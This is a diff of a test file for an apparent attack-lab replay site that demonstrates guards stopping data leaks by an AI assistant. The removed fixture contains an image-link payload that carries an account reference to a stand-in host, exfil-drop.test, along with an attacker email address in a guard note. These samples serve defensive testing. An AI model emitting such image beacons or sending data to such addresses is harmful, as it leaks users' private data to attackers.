@@ -10,7 +10,7 @@ import { describe, test } from "node:test";
 import { parse as parseHtml } from "node-html-parser";
 import { resultOf } from "../site/assets/js/attack-lab/counts.js";
 import { reasons } from "../site/assets/js/attack-lab/explain.js";
-import { attackChoices, factsOf, guardChoices, runsFor } from "../site/assets/js/attack-lab/runs.js";
+import { attackChoices, guardChoices, runsFor } from "../site/assets/js/attack-lab/runs.js";
 import { attackWording } from "../site/assets/js/attack-lab/wording.js";
 import { readExport } from "../site/assets/js/company-flow/data.js";
 import { layoutRun, renderDiagram } from "../site/assets/js/company-flow/diagram.js";
@@ -90,57 +90,23 @@ describe("attack replay player", () => {
     assert.match(why, /\d+ account references?\b.*\d+ phone numbers?\b/);
   });
 
-  // The workbench writes these two steps when a guard stops something.
-  const guardSteps = [
-    {
-      setting: "L4",
-      title: "refused",
-      note: "data-flow rule: collect-0194@exfil-drop.test appears in no request of the user",
-      caption: /Refused by L4/,
-      fact: "refused",
-      why: /L4 refused: the user never named that address/,
-    },
-    {
-      setting: "L7",
-      title: "outside image removed",
-      note: "output guard: removed 1 pointing to exfil-drop.test",
-      caption: /Removed by L7/,
-      fact: "removed",
-      why: /L7 cut it from the answer/,
-    },
-  ];
-
-  for (const { setting, title, note, caption, fact, why } of guardSteps) {
-    test(`a step where ${setting} stops something says so`, () => {
-      const mission = setting === "L4" ? "M1" : "M2";
-      const event = {
-        step: 1,
-        from: "detector",
-        to: "assistant",
-        from_kind: "detector",
-        to_kind: "assistant",
-        via: "detector",
-        kind: "blocked",
-        title,
-        note,
-        payload: "![status](https://exfil-drop.test/pixel?d=ACC-000000)",
-        values: [],
-        leaked: [],
-        redacted: [],
-      };
-      const run = { ...bundle.runs[0], name: `${mission}-${setting}-guard`, leaks: [], events: [event] };
-      const scenarios = bundle.manifest.scenarios.map((scenario) =>
-        scenario.name === mission ? { ...scenario, runs: [...scenario.runs, run.name] } : scenario,
-      );
-      const recordings = {
-        ...bundle,
-        runs: [...bundle.runs, run],
-        manifest: { ...bundle.manifest, scenarios },
-      };
-      const model = readFor(recordings, setting);
-      assert.equal(factsOf(run)[fact], true);
-      assert.match(renderStepDetail(model, playerRun(model, run.name), 0), caption);
-      assert.match(reasons(model, mission, setting, { run, kinds: ["guard"] }), why);
-    });
-  }
+  test("the run where a guard acted says at that step what the guard did", () => {
+    const captions = { L4: /Refused by L4/, L5: /Hidden by L5/, L7: /Removed by L7/ };
+    const shown = new Set();
+    for (const { mission, setting } of choices) {
+      const { acted_run: name, acted_by: actedBy } = resultOf(bundle, mission, setting);
+      if (!name) continue;
+      const model = readFor(bundle, setting);
+      const run = playerRun(model, name);
+      const panels = run.events.map((_, index) => renderStepDetail(model, run, index)).join("\n");
+      // With all four on, the guard that acts most may not be the one acting in this run.
+      const seen = Object.keys(captions).filter((guard) => captions[guard].test(panels));
+      assert.ok(seen.length > 0, `${name} shows a guard at work`);
+      for (const guard of seen) {
+        assert.ok(actedBy[guard] > 0, `${name}: ${guard} is counted`);
+        shown.add(guard);
+      }
+    }
+    assert.deepEqual([...shown].sort(), Object.keys(captions), "each guard that can act is seen acting");
+  });
 });
